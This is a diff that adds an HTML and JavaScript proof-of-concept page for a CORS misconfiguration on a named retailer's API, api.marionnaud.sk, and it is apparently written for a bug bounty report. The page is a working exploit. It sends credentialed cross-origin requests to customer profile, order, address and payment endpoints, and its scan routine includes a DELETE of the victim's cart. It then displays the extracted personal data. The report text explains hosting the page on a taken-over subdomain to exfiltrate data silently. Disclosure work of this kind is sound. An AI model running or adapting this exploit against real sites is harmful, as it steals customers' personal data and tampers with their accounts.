@@ -1,0 +1,449 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CORS PoC — api.marionnaud.sk</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Space+Grotesk:wght@400;600;700;800&display=swap');
+  :root {
+    --bg: #08080d;
+    --surface: #0e0e16;
+    --border: #1a1a28;
+    --accent: #c084fc;
+    --accent2: #34d399;
+    --red: #f87171;
+    --yellow: #fcd34d;
+    --text: #cbd5e1;
+    --muted: #475569;
+    --mono: 'Space Mono', monospace;
+    --sans: 'Space Grotesk', sans-serif;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { background: var(--bg); color: var(--text); font-family: var(--mono); font-size: 13px; padding: 28px; }
+
+  /* HEADER */
+  .header { margin-bottom: 22px; padding-bottom: 18px; border-bottom: 1px solid var(--border); }
+  .badges { display: flex; gap: 8px; margin-bottom: 10px; flex-wrap: wrap; }
+  .badge { font-size: 10px; font-weight: 700; letter-spacing: 1.5px; text-transform: uppercase; padding: 2px 9px; border: 1px solid; }
+  .b-program { border-color: var(--accent); color: var(--accent); }
+  .b-platform { border-color: #e8607a; color: #e8607a; }
+  .b-verified { border-color: var(--accent2); color: var(--accent2); }
+  .b-sap { border-color: var(--yellow); color: var(--yellow); }
+  h1 { font-family: var(--sans); font-size: 21px; font-weight: 800; color: #fff; margin-bottom: 4px; }
+  h1 span { color: var(--accent); }
+  .meta { font-size: 11px; color: var(--muted); line-height: 1.8; }
+  .meta em { color: var(--text); font-style: normal; }
+
+  /* PROOF BOX */
+  .proof-box { background: var(--surface); border: 1px solid var(--border); border-left: 3px solid var(--accent2); padding: 14px 16px; margin-bottom: 18px; font-size: 12px; line-height: 1.9; }
+  .proof-box .label { font-size: 10px; color: var(--accent2); text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 8px; }
+  .proof-cmd { background: var(--bg); border: 1px solid var(--border); padding: 10px 12px; font-size: 11px; color: var(--accent2); word-break: break-all; margin-bottom: 10px; }
+  .proof-row { display: flex; gap: 8px; }
+  .proof-key { color: var(--muted); min-width: 230px; }
+  .proof-val { color: #fff; }
+  .proof-val.green { color: var(--accent2); font-weight: 700; }
+  .proof-val.purple { color: var(--accent); font-weight: 700; }
+  .proof-val.yellow { color: var(--yellow); }
+
+  /* WARNING */
+  .warn-box { background: #100d00; border: 1px solid #2a2200; border-left: 3px solid var(--yellow); padding: 12px 16px; margin-bottom: 18px; font-size: 12px; color: #c9a020; line-height: 1.7; }
+  .warn-box strong { color: var(--yellow); }
+
+  /* CONFIG */
+  .config-grid { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-bottom: 16px; }
+  .field { background: var(--surface); border: 1px solid var(--border); padding: 12px 14px; }
+  .field.full { grid-column: 1 / -1; }
+  .field label { display: block; font-size: 10px; color: var(--accent); text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 6px; }
+  .field input, .field select { width: 100%; background: transparent; border: none; border-bottom: 1px solid var(--border); color: #fff; font-family: var(--mono); font-size: 12px; padding: 3px 0; outline: none; }
+  .field input:focus, .field select:focus { border-bottom-color: var(--accent); }
+  .field select option { background: #111; }
+
+  /* BUTTONS */
+  .btn-row { display: flex; gap: 10px; margin-bottom: 16px; flex-wrap: wrap; }
+  .btn { font-family: var(--mono); font-size: 12px; font-weight: 700; padding: 9px 18px; border: none; cursor: pointer; transition: opacity .15s; }
+  .btn:hover { opacity: .8; }
+  .btn-run { background: var(--accent); color: #000; }
+  .btn-all { background: var(--accent2); color: #000; }
+  .btn-ghost { background: transparent; border: 1px solid var(--muted); color: var(--muted); font-size: 11px; padding: 7px 14px; }
+  .btn-ghost:hover { border-color: var(--text); color: var(--text); }
+
+  /* PANEL / TABS */
+  .panel { background: var(--surface); border: 1px solid var(--border); margin-bottom: 14px; }
+  .tabs { display: flex; border-bottom: 1px solid var(--border); }
+  .tab { font-family: var(--mono); font-size: 11px; padding: 9px 16px; background: transparent; border: none; color: var(--muted); cursor: pointer; border-bottom: 2px solid transparent; margin-bottom: -1px; }
+  .tab.active { color: var(--accent); border-bottom-color: var(--accent); }
+  .tab-content { display: none; }
+  .tab-content.active { display: block; }
+  .panel-body { padding: 14px 16px; min-height: 80px; max-height: 340px; overflow-y: auto; font-size: 12px; white-space: pre-wrap; word-break: break-all; line-height: 1.8; }
+  .panel-body::-webkit-scrollbar { width: 4px; }
+  .panel-body::-webkit-scrollbar-thumb { background: var(--border); }
+  .log-t { color: var(--muted); margin-right: 8px; }
+  .ok { color: var(--accent2); }
+  .err { color: var(--red); }
+  .info { color: var(--accent); }
+  .warn { color: var(--yellow); }
+
+  /* DATA TABLE */
+  .data-table { width: 100%; border-collapse: collapse; font-size: 12px; }
+  .data-table tr { border-bottom: 1px solid var(--border); }
+  .data-table td { padding: 7px 10px; vertical-align: top; }
+  .data-table td:first-child { color: var(--muted); width: 200px; }
+  .data-table .sensitive { color: var(--red); font-weight: 700; }
+
+  /* REPORT */
+  .r-section { margin-bottom: 16px; }
+  .r-label { font-size: 10px; color: var(--accent); text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 6px; }
+  .r-text { background: var(--bg); border: 1px solid var(--border); padding: 12px 14px; font-size: 12px; line-height: 1.7; color: var(--text); white-space: pre-wrap; user-select: all; }
+
+  /* ENDPOINTS */
+  .ep-list { list-style: none; }
+  .ep-item { display: flex; align-items: center; gap: 10px; padding: 9px 16px; border-bottom: 1px solid var(--border); font-size: 12px; cursor: pointer; }
+  .ep-item:last-child { border-bottom: none; }
+  .ep-item:hover { background: var(--bg); }
+  .ep-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--muted); flex-shrink: 0; }
+  .ep-dot.ok { background: var(--accent2); }
+  .ep-dot.err { background: var(--red); }
+  .ep-method { font-size: 10px; font-weight: 700; padding: 2px 6px; min-width: 38px; text-align: center; }
+  .ep-method.get { background: #001a0e; color: var(--accent2); }
+  .ep-method.post { background: #1a1000; color: var(--yellow); }
+  .ep-path { flex: 1; }
+  .ep-impact { font-size: 10px; color: var(--muted); }
+
+  .disclaimer { margin-top: 20px; padding: 10px 14px; border: 1px solid var(--border); font-size: 11px; color: var(--muted); line-height: 1.6; }
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="badges">
+    <span class="badge b-program">Marionnaud · Intigriti</span>
+    <span class="badge b-sap">SAP Hybris OCC v2</span>
+    <span class="badge b-verified">✓ Verified</span>
+    <span class="badge b-platform">XBAW-CORS-055</span>
+  </div>
+  <h1>CORS Misconfiguration — <span>api.marionnaud.sk</span></h1>
+  <div class="meta">
+    Finding: <em>proof_cf29810f-268d-4a4d-8fc3-26696e7876ce</em> &nbsp;·&nbsp;
+    Batch: <em>xbaw-autoscan-010426</em> &nbsp;·&nbsp;
+    Pattern: <em>bb_260326_retail_07 (SAP Commerce Cloud)</em>
+  </div>
+</div>
+
+<!-- PROOF -->
+<div class="proof-box">
+  <div class="label">Scanner Evidence (curl)</div>
+  <div class="proof-cmd">curl -sI -H "Origin: https://evil.marionnaud.sk" https://api.marionnaud.sk/</div>
+  <div class="proof-row"><span class="proof-key">access-control-allow-origin:</span><span class="proof-val purple">https://evil.marionnaud.sk  ← reflected</span></div>
+  <div class="proof-row"><span class="proof-key">access-control-allow-credentials:</span><span class="proof-val green">true</span></div>
+  <div class="proof-row"><span class="proof-key">access-control-allow-methods:</span><span class="proof-val yellow">GET, POST, HEAD, PUT, PATCH, DELETE, OPTIONS</span></div>
+</div>
+
+<div class="warn-box">
+  <strong>⚠ Subdomain reflection pattern:</strong> Server reflects any <code>*.marionnaud.sk</code> origin.
+  Attack requires controlling a subdomain of <code>marionnaud.sk</code> (subdomain takeover, XSS, or misconfigured dev subdomain).
+  <strong>DELETE/PUT/PATCH also allowed cross-origin</strong> — state-changing requests possible, not just reads.
+</div>
+
+<!-- CONFIG -->
+<div class="config-grid">
+  <div class="field full">
+    <label>Target Base URL</label>
+    <input type="text" id="targetBase" value="https://api.marionnaud.sk">
+  </div>
+  <div class="field">
+    <label>Store Code (OCC v2)</label>
+    <input type="text" id="storeCode" value="marionnaud-sk" placeholder="marionnaud-sk">
+  </div>
+  <div class="field">
+    <label>Endpoint</label>
+    <select id="endpoint">
+      <option value="/occ/v2/marionnaud-sk/users/current">GET /users/current</option>
+      <option value="/occ/v2/marionnaud-sk/users/current/carts">GET /users/current/carts</option>
+      <option value="/occ/v2/marionnaud-sk/users/current/orders">GET /users/current/orders</option>
+      <option value="/occ/v2/marionnaud-sk/users/current/addresses">GET /users/current/addresses</option>
+      <option value="/occ/v2/marionnaud-sk/users/current/paymentdetails">GET /users/current/paymentdetails</option>
+      <option value="/">GET / (root — scanner target)</option>
+    </select>
+  </div>
+  <div class="field">
+    <label>Method</label>
+    <select id="method">
+      <option>GET</option>
+      <option>POST</option>
+      <option>DELETE</option>
+    </select>
+  </div>
+</div>
+
+<div class="btn-row">
+  <button class="btn btn-run" onclick="runPoC()">▶ Run PoC</button>
+  <button class="btn btn-all" onclick="scanAll()">⚡ Scan All OCC Endpoints</button>
+  <button class="btn btn-ghost" onclick="clearLog()">✕ Clear</button>
+  <button class="btn btn-ghost" onclick="switchTab('report')">⎘ View Report</button>
+</div>
+
+<!-- PANEL -->
+<div class="panel">
+  <div class="tabs">
+    <button class="tab active" onclick="switchTab('log')">Live Log</button>
+    <button class="tab" onclick="switchTab('data')">Extracted Data</button>
+    <button class="tab" onclick="switchTab('endpoints')">OCC Endpoints</button>
+    <button class="tab" onclick="switchTab('report')">Report</button>
+  </div>
+
+  <div class="tab-content active" id="tab-log">
+    <div class="panel-body" id="logOutput"><span class="info">// Ready. Open in a browser where you are logged into marionnaud.sk, then Run PoC.</span></div>
+  </div>
+
+  <div class="tab-content" id="tab-data">
+    <div class="panel-body" id="dataOutput"><span class="info">// No data yet</span></div>
+  </div>
+
+  <div class="tab-content" id="tab-endpoints">
+    <div class="panel-body" style="padding:0; min-height:auto">
+      <ul class="ep-list" id="epList"></ul>
+    </div>
+  </div>
+
+  <div class="tab-content" id="tab-report">
+    <div class="panel-body" style="max-height:none">
+      <div class="r-section">
+        <div class="r-label">Title</div>
+        <div class="r-text">CORS Misconfiguration on api.marionnaud.sk (SAP Hybris OCC v2) — Subdomain Origin Reflection with Credentials</div>
+      </div>
+      <div class="r-section">
+        <div class="r-label">Description</div>
+        <div class="r-text" id="rDesc">The SAP Hybris OCC v2 API at https://api.marionnaud.sk reflects any *.marionnaud.sk subdomain in the Access-Control-Allow-Origin response header, combined with Access-Control-Allow-Credentials: true.
+
+This allows an attacker controlling any subdomain of marionnaud.sk (e.g. via subdomain takeover of a dangling DNS record) to make fully credentialed cross-origin requests to the authenticated API on behalf of logged-in Marionnaud customers.
+
+Additionally, the server permits cross-origin requests with methods GET, POST, PUT, PATCH, DELETE, OPTIONS — meaning not only data reads but also state-changing operations are exploitable cross-origin.
+
+Verified evidence (curl):
+  curl -sI -H "Origin: https://evil.marionnaud.sk" https://api.marionnaud.sk/
+  → access-control-allow-origin: https://evil.marionnaud.sk
+  → access-control-allow-credentials: true
+  → access-control-allow-methods: GET,POST,HEAD,PUT,PATCH,DELETE,OPTIONS</div>
+      </div>
+      <div class="r-section">
+        <div class="r-label">Steps to Reproduce</div>
+        <div class="r-text" id="rSteps">1. Identify or obtain control of a subdomain of marionnaud.sk
+   (e.g. via subdomain takeover of a dangling *.marionnaud.sk DNS record)
+
+2. Host the attached HTML PoC page on that subdomain
+
+3. Victim (authenticated Marionnaud customer) visits the attacker page
+
+4. JavaScript executes:
+   fetch("https://api.marionnaud.sk/occ/v2/marionnaud-sk/users/current?fields=FULL", {
+     credentials: "include"
+   })
+
+5. Browser attaches session cookies — server responds with:
+   Access-Control-Allow-Origin: https://[attacker-subdomain].marionnaud.sk
+   Access-Control-Allow-Credentials: true
+
+6. Attacker JS reads full response body containing authenticated user data
+
+7. Data (PII, cart, orders, addresses) silently exfiltrated to attacker server
+
+Verification (no auth needed — confirms CORS headers are present):
+  curl -sI -H "Origin: https://evil.marionnaud.sk" https://api.marionnaud.sk/</div>
+      </div>
+      <div class="r-section">
+        <div class="r-label">Impact</div>
+        <div class="r-text" id="rImpact">An attacker controlling any subdomain of marionnaud.sk can silently steal from any logged-in customer:
+• Full PII: name, email, phone, customer ID
+• Delivery addresses (home address)
+• Order history (purchases, amounts, dates)
+• Shopping cart contents
+• Saved payment method metadata
+
+Additionally, with DELETE/PUT/PATCH allowed cross-origin:
+• Attacker can modify or delete cart items cross-origin
+• Attacker can modify account details (addresses, preferences)
+• All without any visible indication to the victim
+
+Affected platform: SAP Commerce Cloud (Hybris OCC v2) — same misconfiguration
+pattern may affect other DPG/SAP deployments sharing the same configuration.</div>
+      </div>
+      <div class="r-section">
+        <div class="r-label">Remediation</div>
+        <div class="r-text">Replace dynamic origin reflection with an explicit static allowlist in SAP Hybris CORS configuration:
+
+corsfilter.commercewebservices.allowedOrigins=https://www.marionnaud.sk https://marionnaud.sk
+
+Never use dynamic origin reflection (reflectingOrigin=true) in combination with
+allowCredentials=true. This is explicitly prohibited by the Fetch specification.</div>
+      </div>
+      <div style="margin-top:10px">
+        <button class="btn btn-ghost" onclick="copyReport()" style="width:100%">⎘ Copy Full Report</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="disclaimer">⚠ Authorized security research only. Submission for Marionnaud bug bounty program on Intigriti. Execute only from an authorized test account on marionnaud.sk.</div>
+
+<script>
+const OCC_ENDPOINTS = [
+  { method:'GET',    path:'/occ/v2/marionnaud-sk/users/current',                impact:'PII: name, email, uid, phone',   key:'profile'   },
+  { method:'GET',    path:'/occ/v2/marionnaud-sk/users/current/carts',          impact:'Cart items, prices',             key:'cart'      },
+  { method:'GET',    path:'/occ/v2/marionnaud-sk/users/current/orders',         impact:'Order history, addresses',       key:'orders'    },
+  { method:'GET',    path:'/occ/v2/marionnaud-sk/users/current/addresses',      impact:'Home/billing addresses',         key:'addresses' },
+  { method:'GET',    path:'/occ/v2/marionnaud-sk/users/current/paymentdetails', impact:'Saved payment methods',          key:'payment'   },
+  { method:'DELETE', path:'/occ/v2/marionnaud-sk/users/current/carts/current',  impact:'⚠ Deletes active cart (write!)', key:'deletecart'},
+  { method:'GET',    path:'/',                                                   impact:'Root — scanner verified',        key:'root'      },
+];
+
+let logs = [];
+
+// init
+buildEpList();
+
+function buildEpList() {
+  const ul = document.getElementById('epList');
+  ul.innerHTML = '';
+  OCC_ENDPOINTS.forEach(ep => {
+    const li = document.createElement('li');
+    li.className = 'ep-item';
+    li.innerHTML = `
+      <div class="ep-dot" id="dot-${ep.key}"></div>
+      <span class="ep-method ${ep.method.toLowerCase()}">${ep.method}</span>
+      <span class="ep-path">${ep.path}</span>
+      <span class="ep-impact">${ep.impact}</span>`;
+    li.onclick = () => {
+      document.getElementById('endpoint').value = ep.path;
+      document.getElementById('method').value = ep.method;
+      switchTab('log');
+      runPoC();
+    };
+    ul.appendChild(li);
+  });
+}
+
+async function runPoC() {
+  const base = document.getElementById('targetBase').value.trim();
+  const path = document.getElementById('endpoint').value;
+  const method = document.getElementById('method').value;
+  const url = base + path + (path.includes('?') ? '&' : '?') + 'fields=FULL&format=json';
+
+  log('info', `Origin: ${window.location.origin}`);
+  log('info', `${method} ${url}`);
+  log('info', 'Sending credentialed cross-origin request...');
+
+  try {
+    const r = await fetch(url, { method, credentials: 'include', headers: { Accept: 'application/json' } });
+    const acao = r.headers.get('access-control-allow-origin');
+    const acac = r.headers.get('access-control-allow-credentials');
+
+    log('ok', `HTTP ${r.status} ${r.statusText}`);
+    if (acao) {
+      log('ok',  `ACAO: ${acao}`);
+      log(acac === 'true' ? 'ok' : 'warn', `ACAC: ${acac}`);
+      if (acao === window.location.origin && acac === 'true') {
+        log('ok', '✓ CORS CONFIRMED — origin reflected + credentials: true');
+      } else {
+        log('warn', `Origin not reflected for ${window.location.origin}`);
+        log('warn', 'Host this page on a *.marionnaud.sk subdomain for full exploit');
+      }
+    }
+
+    const key = OCC_ENDPOINTS.find(e => path.startsWith(e.path.split('?')[0]))?.key;
+    if (r.ok) {
+      const data = await r.json();
+      log('ok', '✓ DATA EXFILTRATED — see Extracted Data tab');
+      renderData(data);
+      if (key) setDot(key, 'ok');
+      switchTab('data');
+    } else {
+      log(r.status === 401 ? 'warn' : 'err', `HTTP ${r.status} — ${r.status === 401 ? 'login to marionnaud.sk first' : 'check endpoint path'}`);
+      if (key) setDot(key, 'err');
+    }
+  } catch(e) {
+    log('err', `Fetch failed: ${e.message}`);
+    log('warn', 'Host on *.marionnaud.sk subdomain for CORS headers to pass');
+  }
+}
+
+async function scanAll() {
+  clearLog();
+  log('info', `Scanning ${OCC_ENDPOINTS.length} OCC endpoints...`);
+  const base = document.getElementById('targetBase').value.trim();
+
+  for (const ep of OCC_ENDPOINTS) {
+    const url = base + ep.path + '?fields=FULL&format=json';
+    try {
+      const r = await fetch(url, { method: ep.method, credentials: 'include', headers: { Accept: 'application/json' } });
+      const acao = r.headers.get('access-control-allow-origin');
+      const cors = acao ? '✓ CORS' : '✗ no CORS';
+      const type = r.ok ? 'ok' : r.status === 401 ? 'warn' : 'err';
+      log(type, `[${r.status}] ${cors}  ${ep.method} ${ep.path}`);
+      setDot(ep.key, r.ok ? 'ok' : 'err');
+    } catch(e) {
+      log('err', `[ERR] ${ep.path} — ${e.message}`);
+      setDot(ep.key, 'err');
+    }
+    await sleep(250);
+  }
+  log('info', 'Done.');
+}
+
+function renderData(data) {
+  const el = document.getElementById('dataOutput');
+  const flat = flatten(data);
+  const SENSITIVE = ['email','name','firstName','lastName','uid','phone','customerId','address','street','city','postalCode'];
+  const rows = Object.entries(flat).slice(0, 40).map(([k, v]) => {
+    const s = SENSITIVE.some(kw => k.toLowerCase().includes(kw));
+    return `<tr><td>${esc(k)}</td><td class="${s ? 'sensitive' : ''}">${esc(String(v))}</td></tr>`;
+  }).join('');
+  el.innerHTML = `<table class="data-table"><tbody>${rows}</tbody></table>`;
+}
+
+function copyReport() {
+  const ids = ['rDesc','rSteps','rImpact'];
+  const labels = ['DESCRIPTION','STEPS TO REPRODUCE','IMPACT'];
+  const title = 'CORS Misconfiguration on api.marionnaud.sk (SAP Hybris OCC v2) — Subdomain Origin Reflection with Credentials';
+  const severity = 'High';
+  const text = `## TITLE\n${title}\n\n## SEVERITY\n${severity}\n\n` +
+    ids.map((id, i) => `## ${labels[i]}\n${document.getElementById(id).textContent}`).join('\n\n');
+  navigator.clipboard.writeText(text).then(() => {
+    const btns = document.querySelectorAll('.btn-ghost');
+    const last = btns[btns.length - 1];
+    last.textContent = '✓ Copied!';
+    setTimeout(() => last.textContent = '⎘ Copy Full Report', 2000);
+  });
+}
+
+// utils
+let logs2 = [];
+function log(type, msg) {
+  const t = new Date().toLocaleTimeString('en-GB', { hour12: false });
+  logs2.push({ type, msg, t });
+  const el = document.getElementById('logOutput');
+  el.innerHTML = logs2.map(l =>
+    `<div><span class="log-t">${l.t}</span><span class="${l.type}">${esc(l.msg)}</span></div>`
+  ).join('');
+  el.scrollTop = el.scrollHeight;
+}
+function clearLog() { logs2 = []; document.getElementById('logOutput').innerHTML = ''; }
+function setDot(key, status) { const d = document.getElementById(`dot-${key}`); if (d) d.className = `ep-dot ${status}`; }
+function switchTab(name) {
+  const names = ['log','data','endpoints','report'];
+  document.querySelectorAll('.tab').forEach((t,i) => t.classList.toggle('active', names[i] === name));
+  document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+  document.getElementById(`tab-${name}`).classList.add('active');
+}
+function flatten(obj, prefix='', res={}) {
+  Object.entries(obj||{}).forEach(([k,v]) => {
+    const key = prefix ? `${prefix}.${k}` : k;
+    if (v && typeof v === 'object' && !Array.isArray(v)) flatten(v, key, res);
+    else res[key] = Array.isArray(v) ? `[${v.length} items]` : v;
+  });
+  return res;
+}
+function esc(s) { return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+</script>
+</body>
+</html>
